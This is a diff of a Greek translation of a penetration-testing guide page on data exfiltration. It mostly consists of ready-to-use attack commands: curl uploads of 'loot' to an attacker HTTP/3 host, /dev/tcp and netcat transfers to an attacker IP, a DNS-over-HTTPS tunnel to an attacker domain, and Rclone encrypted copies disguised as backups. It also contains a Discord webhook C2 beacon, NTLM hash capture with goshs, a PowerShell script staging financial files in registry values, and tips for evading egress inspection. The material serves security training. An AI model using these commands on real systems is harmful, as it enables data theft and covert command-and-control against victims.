@@ -1,19 +1,19 @@
-# Exfiltration
+# <span class="translation-source-anchor" id="exfiltration"></span>Εξαγωγή δεδομένων
 
 {{#include ../banners/hacktricks-training.md}}
 
 > [!TIP]
-> Για ένα παράδειγμα από την αρχή έως το τέλος, όπου γίνεται staging loot στο `C:\Users\Public` και exfiltration με το Rclone, ώστε να μοιάζει με νόμιμα backup, δείτε την παρακάτω ροή εργασίας.
+> Για ένα παράδειγμα από άκρο σε άκρο που αφορά την προετοιμασία των λαφύρων στο `C:\Users\Public` και την εξαγωγή τους με το Rclone, ώστε να μιμούνται νόμιμα αντίγραφα ασφαλείας, δείτε τη ροή εργασιών παρακάτω.
 
 {{#ref}}
 ../windows-hardening/windows-local-privilege-escalation/dll-hijacking/advanced-html-staged-dll-sideloading.md
 {{#endref}}
 
-## Συνήθεις whitelisted domains για exfiltration πληροφοριών
+## <span class="translation-source-anchor" id="commonly-whitelisted-domains-to-exfiltrate-information"></span>Συνήθεις τομείς που βρίσκονται στη λίστα επιτρεπόμενων για εξαγωγή πληροφοριών
 
-Ελέγξτε το [https://lots-project.com/](https://lots-project.com/) για να βρείτε συνήθεις whitelisted domains που μπορούν να αξιοποιηθούν
+Επισκεφτείτε το [https://lots-project.com/](https://lots-project.com/) για να βρείτε συνήθεις τομείς που βρίσκονται στη λίστα επιτρεπόμενων και μπορούν να αξιοποιηθούν καταχρηστικά
 
-## Αντιγραφή\&Επικόλληση Base64
+## <span class="translation-source-anchor" id="copypaste-base64"></span>Αντιγραφή\&Επικόλληση Base64
 
 **Linux**
 
@@ -57,11 +57,11 @@ Start-BitsTransfer -Source $url -Destination $output
 Start-BitsTransfer -Source $url -Destination $output -Asynchronous
 ```
 
-### Αποστολή αρχείων
+### <span class="translation-source-anchor" id="upload-files"></span>Μεταφόρτωση αρχείων
 
 - [**SimpleHttpServerWithFileUploads**](https://gist.github.com/UniIsland/3346170)
-- [**SimpleHttpServer που εμφανίζει GET και POST (καθώς και headers)**](https://gist.github.com/carlospolop/209ad4ed0e06dd3ad099e2fd0ed73149)
-- Python module [uploadserver](https://pypi.org/project/uploadserver/):
+- [**SimpleHttpServer που εκτυπώνει GET και POST (καθώς και κεφαλίδες)**](https://gist.github.com/carlospolop/209ad4ed0e06dd3ad099e2fd0ed73149)
+- Μονάδα Python [uploadserver](https://pypi.org/project/uploadserver/):
 
 ```bash
 # Listen to files
@@ -76,7 +76,7 @@ curl -X POST http://HOST/upload -H -F 'files=@file.txt'
 # curl -X POST http://HOST/upload -H -F 'files=@file.txt' -u hello:world
 ```
 
-### **Διακομιστής HTTPS**
+### <span class="translation-source-anchor" id="https-server"></span>**Διακομιστής HTTPS**
 
 ```python
 # from https://gist.github.com/dergachev/7028596
@@ -121,7 +121,7 @@ if __name__ == "__main__":
 
 ### HTTP/3 / QUIC
 
-Αν οι έλεγχοι εξερχόμενης κίνησης είναι ρυθμισμένοι για επιθεώρηση κλασικού **TCP/443**, αλλά επιτρέπουν την **UDP/443**, η επιβολή του **HTTP/3** μπορεί να μεταφέρει τη μεταφορά σε **QUIC** αντί για TLS-over-TCP. Το endpoint του επιτιθέμενου χρειάζεται εγγενή υποστήριξη HTTP/3 (για παράδειγμα, ένα reverse proxy ή endpoint μεταφόρτωσης που ήδη διαφημίζει `Alt-Svc: h3`).
+Αν οι έλεγχοι εξερχόμενης κίνησης είναι ρυθμισμένοι για επιθεώρηση της κλασικής κίνησης **TCP/443**, αλλά επιτρέπουν τη **UDP/443**, η επιβολή της χρήσης του **HTTP/3** μπορεί να μεταφέρει τη μεταφορά σε **QUIC** αντί για TLS-over-TCP. Το endpoint του επιτιθέμενου χρειάζεται εγγενή υποστήριξη HTTP/3 (για παράδειγμα, έναν reverse proxy ή ένα endpoint μεταφόρτωσης που ήδη διαφημίζει `Alt-Svc: h3`).
 
 ```bash
 # Strict: fail if QUIC/H3 is not available
@@ -135,13 +135,13 @@ curl --alt-svc /tmp/altsvc.cache https://attacker-h3.example/
 curl --alt-svc /tmp/altsvc.cache -T loot.7z https://attacker-h3.example/upload
 ```
 
-Μια ερευνητική εργασία του 2025 (QUIC-Exfil) διαπίστωσε ότι οι κρυπτογραφημένες κεφαλίδες του QUIC και οι δυναμικές αλλαγές διεύθυνσης μπορούν να δυσκολέψουν την ανίχνευση exfiltration σε επίπεδο firewall σε σύγκριση με κανάλια που βασίζονται σε TLS ή DNS. Επίσης, παρουσίασε μια μέθοδο server-preferred-address που συγκαλύπτει το exfiltration ως μετεγκατάσταση σύνδεσης από την πλευρά του server.<sup>[[9]](#references)</sup>
+Μια ερευνητική εργασία του 2025 (QUIC-Exfil) διαπίστωσε ότι οι κρυπτογραφημένες κεφαλίδες του QUIC και οι δυναμικές αλλαγές διευθύνσεων μπορούν να δυσκολέψουν την ανίχνευση εξαγωγής δεδομένων σε επίπεδο τείχους προστασίας περισσότερο απ’ ό,τι τα κανάλια που βασίζονται σε TLS ή DNS, και παρουσίασε μια μέθοδο προτιμώμενης διεύθυνσης διακομιστή που συγκαλύπτει την εξαγωγή δεδομένων ως μετεγκατάσταση σύνδεσης από την πλευρά του διακομιστή.<sup>[[9]](#references)</sup>
 
-### Μεταφορτώσεις σε object storage με pre-signed / delegated πρόσβαση
+### <span class="translation-source-anchor" id="pre-signed--delegated-object-storage-uploads"></span>Μεταφορτώσεις σε αποθηκευτικό χώρο αντικειμένων με προ-υπογεγραμμένα URL / μέσω ανάθεσης
 
-Όταν μπορείτε να δημιουργήσετε ή να αποκτήσετε ένα βραχύβιο **signed URL**, το θύμα χρειάζεται μόνο έναν συνηθισμένο HTTPS client. Έτσι, δεν απαιτείται η εγκατάσταση cloud SDKs ή η χρήση διαπιστευτηρίων μεγάλης διάρκειας στον host.<sup>[[8]](#references)</sup> Μπορεί επίσης να μοιάζει με τη συνηθισμένη κίνηση object storage.
+Όταν μπορείτε να δημιουργήσετε ή να αποκτήσετε ένα βραχύβιο **υπογεγραμμένο URL**, το θύμα χρειάζεται μόνο έναν συνηθισμένο client HTTPS. Έτσι αποφεύγεται η εγκατάσταση SDK υπηρεσιών cloud ή διαπιστευτηρίων μεγάλης διάρκειας στο σύστημα.<sup>[[8]](#references)</sup> Μπορεί επίσης να ενσωματωθεί στην κοινή κίνηση προς αποθηκευτικούς χώρους αντικειμένων.
 
-**Linux / macOS (pre-signed `PUT` στο AWS S3)**
+**Linux / macOS (προ-υπογεγραμμένο `PUT` AWS S3)**
 
 ```bash
 curl -X PUT -T loot.7z \
@@ -149,7 +149,7 @@ curl -X PUT -T loot.7z \
   'https://bucket.s3.amazonaws.com/case123/loot.7z?<presigned-query>'
 ```
 
-**Windows PowerShell (προ-υπογεγραμμένο `PUT` AWS S3)**
+**Windows PowerShell (AWS S3 προ-υπογεγραμμένο `PUT`)**
 
 ```powershell
 Invoke-WebRequest -Method Put -InFile .\loot.7z `
@@ -157,7 +157,7 @@ Invoke-WebRequest -Method Put -InFile .\loot.7z `
   -Uri $presignedUrl
 ```
 
-**Azure Blob SAS URL**
+**Διεύθυνση URL SAS του Azure Blob**
 
 ```bash
 curl -X PUT --data-binary @loot.7z \
@@ -167,14 +167,14 @@ curl -X PUT --data-binary @loot.7z \
 ```
 
 Σημειώσεις:
-- Τα pre-signed URLs / SAS tokens συνήθως περιορίζουν το **path**, τη **μέθοδο HTTP** και τη **λήξη ισχύος**.<sup>[[8]](#references)[[10]](#references)</sup>
+- Τα προϋπογεγραμμένα URL / τα διακριτικά SAS συνήθως περιορίζονται ως προς τη **διαδρομή**, τη **μέθοδο HTTP** και τη **λήξη ισχύος**.<sup>[[8]](#references)[[10]](#references)</sup>
 - Για το Azure Blob `Put Blob`, το `x-ms-blob-type: BlockBlob` είναι υποχρεωτικό.<sup>[[10]](#references)</sup>
-- Αυτό το μοτίβο λειτουργεί καλά με το `curl`, το `Invoke-WebRequest` ή οποιοδήποτε custom implant μπορεί να στείλει ένα ακατέργαστο HTTPS `PUT`.
+- Αυτό το μοτίβο λειτουργεί καλά με `curl`, `Invoke-WebRequest` ή οποιοδήποτε προσαρμοσμένο implant μπορεί να στείλει ένα ακατέργαστο HTTPS `PUT`.
 
 ### goshs
 
-Το [goshs](https://github.com/patrickhener/goshs) είναι ένα εναλλακτικό εργαλείο σε ένα μόνο binary για το `python3 -m http.server`.<sup>[[4]](#references)</sup>
-Υποστηρίζει μεταφόρτωση, λήψη, WebDAV, SFTP, SMB, TLS, authentication, share links και δυνατότητες OOB συνεργασίας (DNS, SMTP, καταγραφή NTLM hash).<sup>[[4]](#references)</sup>
+Το [goshs](https://github.com/patrickhener/goshs) είναι ένα υποκατάστατο του `python3 -m http.server` σε ένα μόνο εκτελέσιμο αρχείο.<sup>[[4]](#references)</sup>
+Υποστηρίζει αποστολή και λήψη αρχείων, WebDAV, SFTP, SMB, TLS, authentication, συνδέσμους κοινής χρήσης και λειτουργίες συνεργασίας OOB (DNS, SMTP, καταγραφή NTLM hash).<sup>[[4]](#references)</sup>
 
 ```bash
 # Serve current directory on port 8000
@@ -205,16 +205,16 @@ goshs -smtp -smtp-domain [REDACTED]
 goshs -tunnel
 ```
 
-## Webhooks (Discord/Slack/Teams) για C2 & Data Exfiltration
+## <span class="translation-source-anchor" id="webhooks-discordslackteams-for-c2--data-exfiltration"></span>Webhooks (Discord/Slack/Teams) για C2 και εξαγωγή δεδομένων
 
-Τα webhooks είναι HTTPS endpoints μόνο εγγραφής που δέχονται JSON και προαιρετικά τμήματα αρχείων. Συνήθως επιτρέπονται προς αξιόπιστα SaaS domains και δεν απαιτούν OAuth/API keys, γεγονός που τα καθιστά χρήσιμα για beaconing και exfiltration με ελάχιστες απαιτήσεις.<sup>[[5]](#references)[[6]](#references)</sup>
+Τα webhooks είναι τελικά σημεία HTTPS μόνο για εγγραφή, τα οποία δέχονται JSON και προαιρετικά τμήματα αρχείων. Συνήθως επιτρέπονται σε αξιόπιστους τομείς SaaS και δεν απαιτούν OAuth/API keys, γεγονός που τα καθιστά χρήσιμα για beaconing και εξαγωγή δεδομένων με ελάχιστες απαιτήσεις.<sup>[[5]](#references)[[6]](#references)</sup>
 
 Βασικές ιδέες:
-- Endpoint: το Discord χρησιμοποιεί https://discord.com/api/webhooks/<id>/<token>
+- Τελικό σημείο: Το Discord χρησιμοποιεί https://discord.com/api/webhooks/<id>/<token>
 - POST multipart/form-data με ένα τμήμα με όνομα payload_json που περιέχει {"content":"..."} και προαιρετικά τμήματα αρχείων με όνομα file.
-- Μοτίβο κύκλου λειτουργίας operator: περιοδικό beacon -> αναγνώριση καταλόγων -> στοχευμένο file exfil -> dump αναγνώρισης -> αναμονή. Οι απαντήσεις HTTP 204 NoContent/200 OK επιβεβαιώνουν την παράδοση.
+- Μοτίβο βρόχου χειριστή: περιοδικό beacon -> αναγνώριση καταλόγων -> στοχευμένη εξαγωγή αρχείων -> απόρριψη δεδομένων αναγνώρισης -> αναμονή. Οι HTTP 204 NoContent/200 OK επιβεβαιώνουν την παράδοση.
 
-PowerShell PoC (Discord):
+PoC PowerShell (Discord):
 
 ```powershell
 # 1) Configure webhook and optional target file
@@ -285,33 +285,57 @@ while ($true) {
 ```
 
 Σημειώσεις:
-- Παρόμοια μοτίβα ισχύουν και για άλλες πλατφόρμες συνεργασίας (Slack/Teams) που χρησιμοποιούν incoming webhooks· προσαρμόστε ανάλογα το URL και το JSON schema.
-- Για DFIR των artifacts της cache του Discord Desktop και ανάκτηση webhook/API, δείτε τη σχετική σελίδα παρακάτω.<sup>[[7]](#references)</sup>
+- Παρόμοια μοτίβα ισχύουν και για άλλες πλατφόρμες συνεργασίας (Slack/Teams) που χρησιμοποιούν εισερχόμενα webhooks· προσαρμόστε ανάλογα το URL και το σχήμα JSON.
+- Για DFIR τεχνουργημάτων cache του Discord Desktop και ανάκτηση μέσω webhook/API, δείτε τη σχετική σελίδα παρακάτω.<sup>[[7]](#references)</sup>
 
 {{#ref}}
 ../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/discord-cache-forensics.md
 {{#endref}}
 
-## Artifacts μητρώου ως κανάλι επιστροφής
+## <span class="translation-source-anchor" id="registry-artifacts-as-a-return-channel"></span>Τεχνουργήματα μητρώου ως κανάλι επιστροφής
 
-Όταν ο κώδικας εκτελείται ήδη σε worker δημιουργίας build ή τεκμηρίωσης και μπορεί να πιστοποιηθεί σε ένα μητρώο πακέτων, το ίδιο το μητρώο μπορεί να χρησιμοποιηθεί ως κανάλι επιστροφής. Στα παραδείγματα GemStuffer, ένα payload δημιούργησε ένα **νέο gem** με αρχεία αποκρίσεων που είχε ανακτήσει και προσπάθησε να το ανεβάσει μέσω του `/api/v1/gems` του RubyGems· ένα άλλο έγραψε την ανακτημένη απόκριση στο `README.md`, αφαίρεσε τον loader του `.yardopts` και προσπάθησε να δημοσιεύσει μια **νέα έκδοση του ίδιου gem**. Αυτό διαφέρει από ένα hook κατά την εγκατάσταση και απαιτεί έγκυρα διαπιστευτήρια δημοσίευσης και εξερχόμενη πρόσβαση στο μητρώο.<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
+Όταν κώδικας εκτελείται ήδη σε έναν worker build ή τεκμηρίωσης και μπορεί να πιστοποιηθεί σε ένα μητρώο πακέτων, το ίδιο το μητρώο μπορεί να χρησιμεύσει ως κανάλι επιστροφής. Στα παραδείγματα GemStuffer, ένα payload δημιούργησε ένα **νέο gem** με αρχεία απόκρισης που είχε ανακτήσει και επιχείρησε να το ανεβάσει μέσω του `/api/v1/gems` του RubyGems· ένα άλλο έγραψε την ανακτημένη απόκριση στο `README.md`, αφαίρεσε τον loader `.yardopts` και επιχείρησε να δημοσιεύσει μια **νέα έκδοση του ίδιου gem**. Αυτό διαφέρει από ένα hook κατά την εγκατάσταση και απαιτεί έγκυρα διαπιστευτήρια δημοσίευσης και εξερχόμενη πρόσβαση στο μητρώο.<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
 
-Μια δεύτερη παραλλαγή χρησιμοποίησε τη **διαμόρφωση webhook του μητρώου ως αποθηκευτικό χώρο**, όχι ως εξερχόμενη callback. Συμπίεσε μια απόκριση με zlib, την κωδικοποίησε σε URL-safe Base64, αφαίρεσε το padding και τη διαχώρισε σε αριθμημένα τμήματα URL, μήκους έως 220 χαρακτήρων. Με ένα key που επιτρέπεται να διαχειρίζεται webhooks, το `POST /api/v1/web_hooks` δέχεται τα `gem_name` και `url`· το `GET /api/v1/web_hooks.json` παραθέτει τα αποθηκευμένα URL για αυτόν τον λογαριασμό. Τα αριθμημένα τμήματα μαζί με έναν δείκτη τέλους επιτρέπουν σε έναν εξουσιοδοτημένο αναγνώστη να ανασυνθέσει τα δεδομένα. Το host `example.com` του παραδείγματος ήταν απλώς ένα placeholder μέσα στην αποθηκευμένη τιμή, όχι ένδειξη λειτουργικού endpoint C2 ή επιτυχούς παράδοσης.<sup>[[13]](#references)[[14]](#references)</sup>
+Μια δεύτερη παραλλαγή χρησιμοποίησε τη **διαμόρφωση webhook του μητρώου ως αποθήκευση**, όχι ως εξερχόμενη επανάκληση. Συμπίεσε μια απόκριση με zlib, την κωδικοποίησε σε Base64 ασφαλές για URL, αφαίρεσε το padding και τη διαίρεσε σε αριθμημένα τμήματα URL έως 220 χαρακτήρες το καθένα. Με ένα κλειδί που επιτρέπεται να διαχειρίζεται webhooks, το `POST /api/v1/web_hooks` δέχεται τα `gem_name` και `url`· το `GET /api/v1/web_hooks.json` παραθέτει τα αποθηκευμένα URL για αυτόν τον λογαριασμό. Τα αριθμημένα τμήματα και ένας δείκτης τέλους επιτρέπουν σε έναν εξουσιοδοτημένο αναγνώστη να ανασυνθέσει τα δεδομένα. Ο κεντρικός υπολογιστής `example.com` του παραδείγματος ήταν απλώς ένα σύμβολο κράτησης θέσης μέσα στην αποθηκευμένη τιμή, όχι απόδειξη λειτουργικού τελικού σημείου C2 ή επιτυχούς παράδοσης.<sup>[[13]](#references)[[14]](#references)</sup>
 
 ```text
 POST /api/v1/web_hooks   gem_name=<owned-gem>&url=https://example.com/A000/<chunk>/
 GET  /api/v1/web_hooks.json   # read stored URLs using the same account's key
 ```
 
-Για το αρχικό [YARD `.yardopts` execution path](../pentesting-web/dependency-confusion.md#related-pattern-package-controlled-documentation-builds), το registry channel αποτελεί μόνο μια πιθανότητα μετά την εκτέλεση. Πρέπει να επιβεβαιωθεί ξεχωριστά ένα επιτυχές `POST` ή κάποιο μεταγενέστερο αναγνώσιμο artifact· τα παραδείγματα που παρατίθενται δείχνουν κυρίως απόπειρες δημοσίευσης και καταχώρισης.<sup>[[12]](#references)[[13]](#references)</sup>
+Για την αρχική [διαδρομή εκτέλεσης του YARD `.yardopts`](../pentesting-web/dependency-confusion.md#related-pattern-package-controlled-documentation-builds), το κανάλι του registry αποτελεί μόνο μια δυνατότητα μετά την εκτέλεση. Μια επιτυχής `POST` ή ένα μεταγενέστερο αναγνώσιμο artifact πρέπει να παρατηρηθεί ξεχωριστά· τα δείγματα που παρατίθενται δείχνουν κυρίως απόπειρες δημοσίευσης και εγγραφής.<sup>[[12]](#references)[[13]](#references)</sup>
 
-## Rclone (exfiltration μέσω cloud/object storage)
+## <span class="translation-source-anchor" id="windows-registry-values-for-staging-and-return"></span>Τιμές του Windows Registry για staging και επιστροφή
 
-Οι σύγχρονοι operators συχνά κάνουν **stage το loot τοπικά** και στη συνέχεια χρησιμοποιούν το [Rclone](https://rclone.org/) για να κάνουν τη μεταφορά να μοιάζει με μια συνηθισμένη εργασία backup ή sync. Ένα πρακτικό μοτίβο είναι:
+Με εκτέλεση κώδικα σε έναν host Windows και δικαίωμα εγγραφής σε κλειδί HKLM, τα περιεχόμενα αρχείων μπορούν να αποθηκευτούν προσωρινά σε τιμές `REG_SZ` αντί για ξεχωριστά αρχεία. Στη ροή εργασιών που αναφέρεται, το PowerShell επέλεξε έως και 40 αρχεία με βάση την επέκταση και το μέγεθος, τα κωδικοποίησε σε Base64 και αποθήκευσε την αρχική διαδρομή και το κωδικοποιημένο περιεχόμενο καθενός σε μια αριθμημένη τιμή κάτω από το `HKLM:\SOFTWARE`. Έγραψε επίσης μια τιμή καταμέτρησης. Αυτό είναι **τοπική προσωρινή αποθήκευση**, όχι εξαγωγή δεδομένων από το ίδιο το registry· η αναφορά περιγράφει ξεχωριστά αντίγραφα SMB και μια αποστολή HTTP.<sup>[[15]](#references)</sup>
+
+Η ίδια αναφορά περιγράφει μια ξεχωριστή απόπειρα ανάκτησης διαπιστευτηρίων αντιγράφων ασφαλείας, η οποία εκτελέστηκε μέσω DCOM/CIM και χρησιμοποίησε το Remote Registry για να επιστρέψει αποτελέσματα από το `HKLM\SOFTWARE\VC31`. Η έκβασή της ήταν άγνωστη. Το συντομευμένο παράδειγμα παρακάτω παρουσιάζει το μοτίβο προσωρινής αποθήκευσης αρχείων οικονομικών στοιχείων, όχι εκείνη την προηγούμενη διαδρομή επιστροφής.<sup>[[15]](#references)</sup>
+
+```powershell
+$files = Get-ChildItem '<share>' -Recurse -File | Where-Object {
+    $_.Length -gt 0 -and $_.Length -lt 700KB -and
+    $_.Extension -match '\.(txt|csv|xls|xlsx|pdf|docx)$'
+} | Select-Object -First 40
+$n = 0
+foreach ($f in $files) {
+    $n++
+    $b64 = [Convert]::ToBase64String([IO.File]::ReadAllBytes($f.FullName))
+    if ($b64.Length -lt 900000) {
+        New-ItemProperty -Path HKLM:\SOFTWARE -Name ('FIN{0:D3}' -f $n) -Value ($f.FullName + '|' + $b64) -PropertyType String -Force | Out-Null
+    }
+}
+New-ItemProperty -Path HKLM:\SOFTWARE -Name FINCOUNT -Value $n -PropertyType String -Force | Out-Null
+```
+
+Τα ονόματα των τιμών είναι αυθαίρετα. Σε αυτό το μοτίβο, ο μετρητής αυξάνεται **πριν** από τον έλεγχο του κωδικοποιημένου μεγέθους. Το αναφερόμενο script καταστέλλει επίσης τα σφάλματα εγγραφής. Επομένως, το `FINCOUNT` καταγράφει τα αρχεία που εξετάστηκαν, όχι κατ’ ανάγκη τις τιμές που εγγράφηκαν· ελέγξτε ποιες τιμές υπάρχουν πράγματι.<sup>[[15]](#references)</sup> Για διαφορετική διαδρομή επιστροφής, δείτε την [ανάκτηση εξόδου WMI με Impacket](../windows-hardening/lateral-movement/wmiexec.md#impacket-wmi-output-retrieval).
+
+## <span class="translation-source-anchor" id="rclone-cloudobject-storage-exfiltration"></span>Rclone (εξαγωγή δεδομένων μέσω cloud/αποθηκευτικού χώρου αντικειμένων)
+
+Οι σύγχρονοι χειριστές συχνά **συγκεντρώνουν το υλικό τοπικά** και έπειτα χρησιμοποιούν το [Rclone](https://rclone.org/) ώστε η μεταφορά να μοιάζει με κανονική εργασία δημιουργίας αντιγράφων ασφαλείας ή συγχρονισμού. Ένα πρακτικό μοτίβο είναι:
 
 1. Ένα κανονικό remote (`s3`, `webdav`, `drive`, `mega`, ...)
-2. Ένα wrapper `crypt`, ώστε **τα περιεχόμενα και τα ονόματα αρχείων να κρυπτογραφούνται client-side**
-3. Προαιρετικά, ένα wrapper `chunker`, αν ο πάροχος επιβάλλει όρια στο μέγεθος των αντικειμένων ή αν θέλετε μικρότερες μονάδες upload
+2. Ένα περιτύλιγμα `crypt`, ώστε **τα περιεχόμενα και τα ονόματα αρχείων να κρυπτογραφούνται στην πλευρά του client**
+3. Ένα προαιρετικό περιτύλιγμα `chunker`, αν ο πάροχος επιβάλλει όρια μεγέθους αντικειμένων ή θέλετε μικρότερες μονάδες μεταφόρτωσης
 
 ```bash
 # 1) Create the storage backend remote (interactive)
@@ -331,9 +355,9 @@ rclone copy /loot secret:$(hostname)-$(date +%F) \
 
 Σημειώσεις:
 - Το `crypt` μπορεί να κρυπτογραφήσει τόσο τα περιεχόμενα όσο και τα ονόματα των αρχείων.<sup>[[3]](#references)</sup>
-- Το `chunker` χωρίζει διαφανώς τα μεγάλα αρχεία και τα επανασυνθέτει κατά τη λήψη.<sup>[[11]](#references)</sup>
-- Το `rclone.conf` αποθηκεύει τα μυστικά του `crypt` σε **obscured** μορφή, η οποία δεν παρέχει ισχυρή προστασία κατά την αποθήκευση.<sup>[[3]](#references)</sup> Για λειτουργίες μικρής διάρκειας, προτιμήστε ένα ειδικό προσωρινό config και διαγράψτε το στη συνέχεια. Αν πρέπει να το διατηρήσετε για μεγαλύτερο διάστημα, προτιμήστε κρυπτογραφημένο χειρισμό config (`RCLONE_CONFIG_PASS` / `--password-command`) αντί να αφήσετε ένα απλό `rclone.conf` στον δίσκο.<sup>[[11]](#references)</sup>
-- Αν ο στόχος συγχρονίζει ήδη **OneDrive**, **Google Drive** ή **Dropbox**, η αντιγραφή loot στον συγχρονισμένο κατάλογο μπορεί να αξιοποιήσει έναν ήδη εγκεκριμένο client, αντί να εγκατασταθεί ένα νέο transfer binary.
+- Το `chunker` διαχωρίζει διαφανώς τα μεγάλα αρχεία σε τμήματα και τα επανασυνθέτει κατά τη λήψη.<sup>[[11]](#references)</sup>
+- Το `rclone.conf` αποθηκεύει τα μυστικά του `crypt` σε **αποκρυμμένη** μορφή, η οποία δεν παρέχει ισχυρή προστασία των δεδομένων σε κατάσταση ηρεμίας.<sup>[[3]](#references)</sup> Για βραχύβιες λειτουργίες, προτιμήστε ένα αποκλειστικό προσωρινό config και αφαιρέστε το στη συνέχεια. Αν πρέπει να το διατηρήσετε για περισσότερο καιρό, προτιμήστε τη διαχείριση κρυπτογραφημένου config (`RCLONE_CONFIG_PASS` / `--password-command`) αντί να αφήσετε ένα απλό `rclone.conf` στον δίσκο.<sup>[[11]](#references)</sup>
+- Αν ο στόχος συγχρονίζει ήδη το **OneDrive**, το **Google Drive** ή το **Dropbox**, η αντιγραφή των δεδομένων loot στον συγχρονισμένο κατάλογο μπορεί να αξιοποιήσει έναν ήδη εγκεκριμένο client, αντί να εγκαταστήσετε ένα νέο δυαδικό αρχείο μεταφοράς.
 
 {{#ref}}
 ../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/local-cloud-storage.md
@@ -341,21 +365,21 @@ rclone copy /loot secret:$(hostname)-$(date +%F) \
 
 ## FTP
 
-### Διακομιστής FTP (Python)
+### <span class="translation-source-anchor" id="ftp-server-python"></span>Διακομιστής FTP (Python)
 
 ```bash
 pip3 install pyftpdlib
 python3 -m pyftpdlib -p 21
 ```
 
-### Διακομιστής FTP (NodeJS)
+### <span class="translation-source-anchor" id="ftp-server-nodejs"></span>Διακομιστής FTP (NodeJS)
 
 ```
 sudo npm install -g ftp-srv --save
 ftp-srv ftp://0.0.0.0:9876 --root /tmp
 ```
 
-### Διακομιστής FTP (pure-ftp)
+### <span class="translation-source-anchor" id="ftp-server-pure-ftp"></span>Διακομιστής FTP (pure-ftp)
 
 ```bash
 apt-get update && apt-get install pure-ftp
@@ -375,7 +399,7 @@ chown -R ftpuser:ftpgroup /ftphome/
 /etc/init.d/pure-ftpd restart
 ```
 
-### **Windows** πελάτης
+### <span class="translation-source-anchor" id="windows-client"></span>**Πελάτης Windows**
 
 ```bash
 #Work well with python. With pure-ftp use fusr:ftp
@@ -390,7 +414,7 @@ ftp -n -v -s:ftp.txt
 
 ## SMB
 
-Kali ως διακομιστής
+Το Kali ως διακομιστής
 
 ```bash
 kali_op1> impacket-smbserver -smb2support kali `pwd` # Share current directory
@@ -399,7 +423,7 @@ kali_op2> smbserver.py -smb2support name /path/folder # Share a folder
 impacket-smbserver -smb2support -user test -password test test `pwd`
 ```
 
-Ή δημιουργήστε ένα smb share **χρησιμοποιώντας samba**:
+Ή δημιουργήστε ένα κοινόχρηστο στοιχείο SMB **χρησιμοποιώντας το Samba**:
 
 ```bash
 apt-get install samba
@@ -427,7 +451,7 @@ WindPS-2> cd new_disk:
 ```
 
 ### goshs
-Το [goshs](https://github.com/patrickhener/goshs) είναι μια εναλλακτική λύση σε ένα μόνο binary που διαμοιράζει αρχεία μέσω SMB και συλλέγει NTLM hashes από clients που συνδέονται.<sup>[[4]](#references)</sup>
+Το [goshs](https://github.com/patrickhener/goshs) είναι μια εναλλακτική λύση ενός μόνο εκτελέσιμου αρχείου, η οποία παρέχει αρχεία μέσω SMB και συλλέγει κατακερματισμούς NTLM από πελάτες που συνδέονται.<sup>[[4]](#references)</sup>
 
 ```bash
 # Start SMB server with NTLM hash capture
@@ -439,7 +463,7 @@ goshs
 
 ## SCP
 
-Ο επιτιθέμενος πρέπει να έχει σε λειτουργία το SSHd.
+Ο επιτιθέμενος πρέπει να έχει το SSHd σε λειτουργία.
 
 ```bash
 scp <username>@<Attacker_IP>:<directory>/<filename>
@@ -447,7 +471,7 @@ scp <username>@<Attacker_IP>:<directory>/<filename>
 
 ## SSHFS
 
-Αν το θύμα έχει SSH, ο επιτιθέμενος μπορεί να προσαρτήσει έναν κατάλογο από το θύμα στο δικό του σύστημα.
+Εάν το θύμα έχει SSH, ο εισβολέας μπορεί να προσαρτήσει έναν κατάλογο από το θύμα στον υπολογιστή του εισβολέα.
 
 ```bash
 sudo apt-get install sshfs
@@ -464,14 +488,14 @@ nc -vn <IP> 4444 < exfil_file
 
 ## /dev/tcp
 
-### Λήψη αρχείου από το θύμα
+### <span class="translation-source-anchor" id="download-file-from-victim"></span>Λήψη αρχείου από το θύμα
 
 ```bash
 nc -lvnp 80 > file #Inside attacker
 cat /path/file > /dev/tcp/10.10.10.10/80 #Inside victim
 ```
 
-### Μεταφόρτωση αρχείου στο θύμα
+### <span class="translation-source-anchor" id="upload-file-to-victim"></span>Μεταφόρτωση αρχείου στο θύμα
 
 ```bash
 nc -w5 -lvnp 80 < file_to_send.txt # Inside attacker
@@ -480,7 +504,7 @@ exec 6< /dev/tcp/10.10.10.10/4444
 cat <&6 > file.txt
 ```
 
-ευχαριστίες στον **@BinaryShadow\_**
+χάρη στον **@BinaryShadow\_**
 
 ## **ICMP**
 
@@ -502,9 +526,9 @@ def process_packet(pkt):
 sniff(iface="tun0", prn=process_packet)
 ```
 
-## DNS over HTTPS (DoH)
+## <span class="translation-source-anchor" id="dns-over-https-doh"></span>DNS μέσω HTTPS (DoH)
 
-Αν το κλασικό DNS μέσω UDP/53 δημιουργεί πολύ θόρυβο ή είναι αποκλεισμένο, αλλά η εξερχόμενη κίνηση HTTPS επιτρέπεται γενικά, το συνηθισμένο μοτίβο exfiltration μέσω DNS labels μπορεί να ενσωματωθεί σε αιτήματα **DoH** προς έναν δημόσιο resolver. Διατηρήστε κάθε label αρκετά κάτω από το όριο των 63 byte και χρησιμοποιήστε ένα ασφαλές για DNS αλφάβητο, όπως το Base32.
+Αν το κλασικό DNS μέσω UDP/53 είναι θορυβώδες ή αποκλεισμένο, αλλά η εξερχόμενη κίνηση HTTPS επιτρέπεται σε μεγάλο βαθμό, το συνηθισμένο μοτίβο εξαγωγής δεδομένων μέσω ετικετών DNS μπορεί να ενσωματωθεί σε αιτήματα **DoH** προς έναν δημόσιο resolver. Διατηρήστε κάθε ετικέτα πολύ μικρότερη από το όριο των 63 byte του DNS και χρησιμοποιήστε ένα αλφάβητο ασφαλές για DNS, όπως το Base32.
 
 ```bash
 # Encode -> split into DNS-safe labels -> send via DoH
@@ -517,13 +541,13 @@ base32 -w0 /tmp/loot.bin | tr -d '=' | tr 'A-Z' 'a-z' | fold -w32 | \
   done
 ```
 
-Στον authoritative DNS server για το `exf.attacker.tld`, ταξινομήστε τα queries με βάση το αριθμητικό πρόθεμα και ανασυνθέστε τη ροή Base32. Έτσι, η μεταφορά παραμένει μέσα στο HTTPS προς τον resolver, αντί να χρησιμοποιεί το κλασικό DNS μέσω UDP/53.<sup>[[2]](#references)</sup>
